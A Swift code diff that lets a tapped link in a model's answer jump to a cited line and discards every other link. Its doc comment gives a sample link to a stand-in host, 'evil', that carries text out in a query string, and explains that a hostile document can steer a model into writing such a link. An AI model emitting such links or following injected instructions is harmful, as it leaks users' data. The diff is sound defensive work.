@@ -11,6 +11,19 @@ public enum LineCitations {
         try! NSRegularExpression(pattern: #"(?i)\b(?:lines?)\s+([1-9]\d{0,6})(?:\s*[-–—]\s*[1-9]\d{0,6})?"#)
     }()
 
+    /// What to do with a link tapped in a model's answer.
+    public enum LinkDecision: Equatable, Sendable {
+        case jumpToLine(Int)
+        case discard
+    }
+
+    /// An answer's links are the model's, and a hostile document can steer it to write
+    /// `[Line 12](https://evil/?q=<text>)`: only a line citation does anything.
+    public static func decision(for url: URL) -> LinkDecision {
+        if let n = line(from: url) { return .jumpToLine(n) }
+        return .discard
+    }
+
     /// The line a citation link names (1-based), or nil.
     public static func line(from url: URL) -> Int? {
         guard url.scheme?.lowercased() == scheme else { return nil }
